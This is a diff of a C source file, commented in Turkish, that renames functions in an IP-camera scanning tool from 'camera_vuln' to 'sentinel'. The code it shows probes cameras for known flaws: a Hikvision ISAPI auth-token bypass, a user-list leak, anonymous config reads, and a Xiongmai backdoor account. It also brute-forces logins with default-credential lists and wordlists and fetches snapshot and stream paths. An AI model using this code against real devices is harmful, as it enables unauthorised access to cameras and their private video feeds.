@@ -1,8 +1,8 @@
 /*
- * camera_vuln.c — Kamera parmak izi + bilinen zafiyet sondalari + ONVIF istemcisi
+ * sentinel_vuln.c — Kamera parmak izi + bilinen zafiyet sondalari + ONVIF istemcisi
  */
-#include "camera_vuln.h"
-#include "cam_net.h"
+#include "sentinel_vuln.h"
+#include "sentinel_net.h"
 
 #include <stdio.h>
 #include <stdlib.h>
@@ -165,12 +165,12 @@ static const char *k_passwords[] = {
     NULL
 };
 
-const char *const *camera_vuln_usernames(int *count) {
+const char *const *sentinel_vuln_usernames(int *count) {
     int n = 0; while (k_users[n]) n++;
     if (count) *count = n;
     return k_users;
 }
-const char *const *camera_vuln_passwords(int *count) {
+const char *const *sentinel_vuln_passwords(int *count) {
     int n = 0; while (k_passwords[n]) n++;
     if (count) *count = n;
     return k_passwords;
@@ -183,7 +183,7 @@ static char          g_wl_user[CV_WL_MAX][48];
 static char          g_wl_pass[CV_WL_MAX][64];
 static int           g_wl_count = 0;
 
-int camera_vuln_load_wordlist(const char *path) {
+int sentinel_vuln_load_wordlist(const char *path) {
     if (!path || !path[0]) return -1;
     FILE *f = fopen(path, "r");
     if (!f) return -1;
@@ -214,15 +214,15 @@ int camera_vuln_load_wordlist(const char *path) {
     return added;
 }
 
-int camera_vuln_wordlist_count(void) { return g_wl_count; }
+int sentinel_vuln_wordlist_count(void) { return g_wl_count; }
 
 /* Harici wordlist kayitlarini dondurur (kombinasyon dongusune eklenir). */
-const CamCred *camera_vuln_wordlist_creds(int *count) {
+const CamCred *sentinel_vuln_wordlist_creds(int *count) {
     if (count) *count = g_wl_count;
     return g_wl;
 }
 
-const CamCred *camera_vuln_default_creds(int *count) {
+const CamCred *sentinel_vuln_default_creds(int *count) {
     int n = 0;
     while (k_default_creds[n].user) n++;
     if (count) *count = n;
@@ -263,7 +263,7 @@ static const InfoEp k_info_eps[] = {
     {NULL, 0, NULL, NULL}
 };
 
-int camera_vuln_fingerprint_http(const char *ip, int port, int tls,
+int sentinel_vuln_fingerprint_http(const char *ip, int port, int tls,
                                  char *vendor, int vlen,
                                  char *model, int mlen,
                                  char *firmware, int flen,
@@ -277,7 +277,7 @@ int camera_vuln_fingerprint_http(const char *ip, int port, int tls,
     char body[8192];
     for (int i = 0; k_info_eps[i].vendor; i++) {
         CamHttpResp r;
-        int rc = cam_http_request(ip, port, tls, "GET", k_info_eps[i].path,
+        int rc = sentinel_net_http_request(ip, port, tls, "GET", k_info_eps[i].path,
                                   NULL, NULL, 1500, body, sizeof(body), &r);
         if (rc != 0) continue;
         if (r.status != 200) continue;
@@ -319,7 +319,7 @@ static unsigned probe_hikvision(const char *ip, int port, int tls, char *detail,
     char path[256];
     snprintf(path, sizeof(path), "/ISAPI/System/deviceInfo?auth=%s", token);
     CamHttpResp r;
-    if (cam_http_request(ip, port, tls, "GET", path, NULL, NULL, 1800, body, sizeof(body), &r) == 0) {
+    if (sentinel_net_http_request(ip, port, tls, "GET", path, NULL, NULL, 1800, body, sizeof(body), &r) == 0) {
         if (r.status == 200 && (contains_ci(body, "<DeviceInfo") || contains_ci(body, "deviceName") || contains_ci(body, "<model>"))) {
             mask |= CAM_VULN_HIK_ISAPI_TOKEN;
             snprintf(detail, dlen, "Hikvision ISAPI auth-token bilgi sizintisi (/ISAPI/System/deviceInfo)");
@@ -327,7 +327,7 @@ static unsigned probe_hikvision(const char *ip, int port, int tls, char *detail,
         }
     }
     snprintf(path, sizeof(path), "/System/deviceInfo?auth=%s", token);
-    if (cam_http_request(ip, port, tls, "GET", path, NULL, NULL, 1800, body, sizeof(body), &r) == 0) {
+    if (sentinel_net_http_request(ip, port, tls, "GET", path, NULL, NULL, 1800, body, sizeof(body), &r) == 0) {
         if (r.status == 200 && (contains_ci(body, "<DeviceInfo") || contains_ci(body, "deviceName"))) {
             mask |= CAM_VULN_HIK_ISAPI_TOKEN;
             snprintf(detail, dlen, "Hikvision eski auth-token bilgi sizintisi (/System/deviceInfo)");
@@ -336,7 +336,7 @@ static unsigned probe_hikvision(const char *ip, int port, int tls, char *detail,
     }
     /* Kullanici listesi sizintisi */
     snprintf(path, sizeof(path), "/Security/users?auth=%s", token);
-    if (cam_http_request(ip, port, tls, "GET", path, NULL, NULL, 1800, body, sizeof(body), &r) == 0) {
+    if (sentinel_net_http_request(ip, port, tls, "GET", path, NULL, NULL, 1800, body, sizeof(body), &r) == 0) {
         if (r.status == 200 && (contains_ci(body, "<UserList") || contains_ci(body, "<userName"))) {
             mask |= CAM_VULN_HIK_USERS;
             if (detail[0]) strncat(detail, "; ", dlen - strlen(detail) - 1);
@@ -351,21 +351,21 @@ static int raw_post(const char *ip, int port, int tls, const char *path,
                     const char *content_type, const char *payload,
                     char *out, int outlen, int *status_out) {
     CamConn c;
-    if (cam_conn_open(&c, ip, port, 2500, tls) != 0) return -1;
+    if (sentinel_net_conn_open(&c, ip, port, 2500, tls) != 0) return -1;
     char req[4096];
     snprintf(req, sizeof(req),
              "POST %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
              "Content-Type: %s\r\nContent-Length: %d\r\nConnection: close\r\n\r\n%s",
              path, ip, content_type, (int)strlen(payload), payload);
-    if (cam_conn_write(&c, req, (int)strlen(req), 2500) <= 0) { cam_conn_close(&c); return -1; }
+    if (sentinel_net_conn_write(&c, req, (int)strlen(req), 2500) <= 0) { sentinel_net_conn_close(&c); return -1; }
     int total = 0; char buf[16384];
     for (;;) {
-        int n = cam_conn_read(&c, buf + total, (int)sizeof(buf) - 1 - total, 1200);
+        int n = sentinel_net_conn_read(&c, buf + total, (int)sizeof(buf) - 1 - total, 1200);
         if (n <= 0) break;
         total += n;
         if (total >= (int)sizeof(buf) - 2) break;
     }
-    cam_conn_close(&c);
+    sentinel_net_conn_close(&c);
     if (total <= 0) return -1;
     buf[total] = '\0';
     int st = 0; char *sp = strchr(buf, ' '); if (sp) st = atoi(sp + 1);
@@ -403,7 +403,7 @@ static unsigned probe_anon_info(const char *ip, int port, int tls, char *detail,
                            "/system.ini?loginuse&loginpas", "/cgi-bin/hi3510/param.cgi?cmd=getserverinfo"};
     for (size_t i = 0; i < sizeof(paths)/sizeof(paths[0]); i++) {
         CamHttpResp r;
-        if (cam_http_request(ip, port, tls, "GET", paths[i], NULL, NULL, 1500, body, sizeof(body), &r) != 0) continue;
+        if (sentinel_net_http_request(ip, port, tls, "GET", paths[i], NULL, NULL, 1500, body, sizeof(body), &r) != 0) continue;
         if (r.status == 200 &&
             (contains_ci(body, "<DeviceInfo") || contains_ci(body, "appAutoStart") ||
              contains_ci(body, "serverName") || contains_ci(body, "deviceType"))) {
@@ -419,11 +419,11 @@ static unsigned probe_anon_info(const char *ip, int port, int tls, char *detail,
 static unsigned probe_xiongmai(const char *ip, int port, int tls, char *detail, int dlen) {
     char raw[64], b64[128], auth[160];
     snprintf(raw, sizeof(raw), "default:tluafed");
-    cam_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
+    sentinel_net_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
     snprintf(auth, sizeof(auth), "Authorization: Basic %s\r\n", b64);
     char body[2048];
     CamHttpResp r;
-    if (cam_http_request(ip, port, tls, "GET", "/", NULL, auth, 1500, body, sizeof(body), &r) == 0) {
+    if (sentinel_net_http_request(ip, port, tls, "GET", "/", NULL, auth, 1500, body, sizeof(body), &r) == 0) {
         if (r.status == 200) {
             snprintf(detail, dlen, "Xiongmai arka kapi hesabi kabul edildi (default:tluafed)");
             return CAM_VULN_XIONGMAI_BACKDOOR;
@@ -432,7 +432,7 @@ static unsigned probe_xiongmai(const char *ip, int port, int tls, char *detail, 
     return 0;
 }
 
-unsigned camera_vuln_probe_authbypass(const char *ip, int port, int tls,
+unsigned sentinel_vuln_probe_authbypass(const char *ip, int port, int tls,
                                       const char *vendor_hint,
                                       char *detail, int dlen) {
     if (detail && dlen) detail[0] = '\0';
@@ -471,7 +471,7 @@ static const char *k_snapshot_paths[] = {
     "/stream.mjpg",
     NULL
 };
-const char *const *camera_vuln_snapshot_paths(int *count) {
+const char *const *sentinel_vuln_snapshot_paths(int *count) {
     int n = 0; while (k_snapshot_paths[n]) n++;
     if (count) *count = n;
     return k_snapshot_paths;
@@ -492,7 +492,7 @@ static void ws_username_token(const char *user, const char *pass, char *out, int
     unsigned char nonce_raw[16];
     for (int i = 0; i < 16; i++) nonce_raw[i] = (unsigned char)(rand() & 0xFF);
     char nonce_b64[64], created[40], digest_b64[64];
-    cam_b64_encode(nonce_raw, 16, nonce_b64, sizeof(nonce_b64));
+    sentinel_net_b64_encode(nonce_raw, 16, nonce_b64, sizeof(nonce_b64));
     iso8601_utc(created, sizeof(created));
 
     unsigned char buf[256];
@@ -500,7 +500,7 @@ static void ws_username_token(const char *user, const char *pass, char *out, int
     memcpy(buf + n, nonce_raw, 16); n += 16;
     n += snprintf((char *)buf + n, sizeof(buf) - n, "%s", created);
     n += snprintf((char *)buf + n, sizeof(buf) - n, "%s", pass ? pass : "");
-    cam_sha1_b64(buf, (size_t)n, digest_b64, sizeof(digest_b64));
+    sentinel_net_sha1_b64(buf, (size_t)n, digest_b64, sizeof(digest_b64));
 
     snprintf(out, outlen,
         "<s:Header><wsse:Security "
@@ -530,7 +530,7 @@ static int onvif_soap(const char *ip, int port, int tls, const char *path,
     } else if (auth_mode == 2 && user && user[0]) {
         char raw[160], b64[256];
         snprintf(raw, sizeof(raw), "%s:%s", user, pass ? pass : "");
-        cam_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
+        sentinel_net_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
         snprintf(extra, sizeof(extra),
                  "Content-Type: application/soap+xml; charset=utf-8\r\n"
                  "Authorization: Basic %s\r\n", b64);
@@ -539,25 +539,25 @@ static int onvif_soap(const char *ip, int port, int tls, const char *path,
     }
 
     CamConn c;
-    if (cam_conn_open(&c, ip, port, 2500, tls) != 0) return -1;
+    if (sentinel_net_conn_open(&c, ip, port, 2500, tls) != 0) return -1;
 
     char req[6144];
     snprintf(req, sizeof(req),
              "POST %s HTTP/1.1\r\nHost: %s\r\nAccept-Encoding: gzip, deflate\r\n"
              "SOAPAction: \"\"\r\n%sContent-Length: %d\r\nConnection: close\r\n\r\n%s",
              path, ip, extra, (int)strlen(body_xml), body_xml);
-    if (cam_conn_write(&c, req, (int)strlen(req), 2500) <= 0) { cam_conn_close(&c); return -1; }
+    if (sentinel_net_conn_write(&c, req, (int)strlen(req), 2500) <= 0) { sentinel_net_conn_close(&c); return -1; }
 
     /* Yaniti oku */
     int total = 0;
     char rbuf[16384];
     for (;;) {
-        int n = cam_conn_read(&c, rbuf + total, (int)sizeof(rbuf) - 1 - total, 1500);
+        int n = sentinel_net_conn_read(&c, rbuf + total, (int)sizeof(rbuf) - 1 - total, 1500);
         if (n <= 0) break;
         total += n;
         if (total > (int)sizeof(rbuf) - 2) break;
     }
-    cam_conn_close(&c);
+    sentinel_net_conn_close(&c);
     if (total <= 0) return -1;
     rbuf[total] = '\0';
 
@@ -572,20 +572,20 @@ static int onvif_soap(const char *ip, int port, int tls, const char *path,
         const char *w = strcasestr(rbuf, "WWW-Authenticate:");
         if (w && strcasestr(w, "digest")) {
             char authhdr[768];
-            cam_http_digest_header(user, pass, w, "POST", path, authhdr, sizeof(authhdr));
+            sentinel_net_http_digest_header(user, pass, w, "POST", path, authhdr, sizeof(authhdr));
             CamConn c2;
-            if (cam_conn_open(&c2, ip, port, 2500, tls) == 0) {
+            if (sentinel_net_conn_open(&c2, ip, port, 2500, tls) == 0) {
                 char req2[6144];
                 snprintf(req2, sizeof(req2),
                          "POST %s HTTP/1.1\r\nHost: %s\r\nAccept-Encoding: gzip, deflate\r\n"
                          "SOAPAction: \"\"\r\nContent-Type: application/soap+xml; charset=utf-8\r\n"
                          "%sContent-Length: %d\r\nConnection: close\r\n\r\n%s",
                          path, ip, authhdr, (int)strlen(body_xml), body_xml);
-                if (cam_conn_write(&c2, req2, (int)strlen(req2), 2500) > 0) {
+                if (sentinel_net_conn_write(&c2, req2, (int)strlen(req2), 2500) > 0) {
                     int t2 = 0;
                     char rb2[16384];
                     for (;;) {
-                        int n2 = cam_conn_read(&c2, rb2 + t2, (int)sizeof(rb2) - 1 - t2, 1500);
+                        int n2 = sentinel_net_conn_read(&c2, rb2 + t2, (int)sizeof(rb2) - 1 - t2, 1500);
                         if (n2 <= 0) break;
                         t2 += n2;
                         if (t2 > (int)sizeof(rb2) - 2) break;
@@ -600,11 +600,11 @@ static int onvif_soap(const char *ip, int port, int tls, const char *path,
                             memcpy(out, rb2, n); out[n] = '\0';
                         }
                         if (auth_used) *auth_used = 3;
-                        cam_conn_close(&c2);
+                        sentinel_net_conn_close(&c2);
                         return status;
                     }
                 }
-                cam_conn_close(&c2);
+                sentinel_net_conn_close(&c2);
             }
         }
     }
@@ -765,22 +765,22 @@ static int cv_get_auth(const char *ip, int port, int tls, const char *path,
     if (user && user[0]) {
         char raw[192], b64[320];
         snprintf(raw, sizeof(raw), "%s:%s", user, pass ? pass : "");
-        cam_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
+        sentinel_net_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
         snprintf(ahdr, sizeof(ahdr), "Authorization: Basic %s\r\n", b64);
     }
     CamHttpResp r;
     memset(&r, 0, sizeof(r));
-    if (cam_http_request(ip, port, tls, "GET", path, NULL, ahdr, tmo,
+    if (sentinel_net_http_request(ip, port, tls, "GET", path, NULL, ahdr, tmo,
                          body, bodylen, &r) != 0)
         return -1;
-    if (r.status == 401 && user && user[0] && cam_wwwauth_is_digest(r.www_auth)) {
+    if (r.status == 401 && user && user[0] && sentinel_net_wwwauth_is_digest(r.www_auth)) {
         char dh[768];
-        cam_http_digest_header(user, pass ? pass : "", r.www_auth, "GET", path,
+        sentinel_net_http_digest_header(user, pass ? pass : "", r.www_auth, "GET", path,
                                dh, sizeof(dh));
         if (dh[0]) {
             CamHttpResp r2;
             memset(&r2, 0, sizeof(r2));
-            cam_http_request(ip, port, tls, "GET", path, NULL, dh, tmo,
+            sentinel_net_http_request(ip, port, tls, "GET", path, NULL, dh, tmo,
                              body, bodylen, &r2);
             if (status_out) *status_out = r2.status;
             return 0;
@@ -824,7 +824,7 @@ static int cv_foscam_login(const char *ip, int port, int tls,
         /* oturum kimligi usr/pwd'nin base64'udur (Foscam) */
         char raw[192], b64[320];
         snprintf(raw, sizeof(raw), "%s:%s", user, pass ? pass : "");
-        cam_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
+        sentinel_net_b64_encode((const unsigned char *)raw, (int)strlen(raw), b64, sizeof(b64));
         if (session && slen) snprintf(session, slen, "CGI:%s", b64);
         return 1;
     }
@@ -841,7 +841,7 @@ static int cv_reolink_login(const char *ip, int port, int tls,
              "\"password\":\"%s\"}}}]", user, pass ? pass : "");
     CamHttpResp r;
     memset(&r, 0, sizeof(r));
-    if (cam_http_request(ip, port, tls, "POST", "/api.cgi?cmd=Login", NULL,
+    if (sentinel_net_http_request(ip, port, tls, "POST", "/api.cgi?cmd=Login", NULL,
                          NULL, tmo, body, sizeof(body), &r) != 0)
         return 0;
     if (r.status == 200 && (contains_ci(body, "\"Token\"") && contains_ci(body, "\"name\""))) {
@@ -873,7 +873,7 @@ static int cv_verify_cookie(const char *ip, int port, int tls,
     for (int i = 0; k_authcheck_paths[i]; i++) {
         CamHttpResp r;
         memset(&r, 0, sizeof(r));
-        if (cam_http_request(ip, port, tls, "GET", k_authcheck_paths[i], NULL,
+        if (sentinel_net_http_request(ip, port, tls, "GET", k_authcheck_paths[i], NULL,
                              hdr, tmo, body, sizeof(body), &r) != 0)
             continue;
         if (r.status == 200 &&
@@ -903,7 +903,7 @@ static int cv_generic_login(const char *ip, int port, int tls,
         snprintf(path, sizeof(path), paths[i], user, pass ? pass : "");
         CamHttpResp r;
         memset(&r, 0, sizeof(r));
-        if (cam_http_request(ip, port, tls, "GET", path, NULL, NULL, tmo,
+        if (sentinel_net_http_request(ip, port, tls, "GET", path, NULL, NULL, tmo,
                              body, sizeof(body), &r) != 0)
             continue;
         if (!r.set_cookie[0]) continue;
@@ -916,7 +916,7 @@ static int cv_generic_login(const char *ip, int port, int tls,
     return 0;
 }
 
-int camera_vuln_http_auth(const char *ip, int port, int tls,
+int sentinel_vuln_http_auth(const char *ip, int port, int tls,
                           const char *vendor_hint,
                           const char *user, const char *pass,
                           char *session_out, int slen,
